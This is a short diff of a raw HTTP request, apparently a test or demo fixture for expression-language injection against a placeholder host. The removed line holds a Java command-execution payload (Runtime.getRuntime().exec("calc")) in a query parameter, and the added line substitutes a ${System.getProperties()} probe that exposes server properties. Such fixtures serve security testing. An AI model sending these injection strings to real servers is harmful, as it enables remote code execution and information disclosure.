@@ -1,4 +1,4 @@
-GET /a?s=p%3Djava.lang.Runtime.getRuntime().exec("calc") HTTP/1.1
+GET /a?s=${System.getProperties()} HTTP/1.1
 Host: demo.example.com
 Connection: close
 
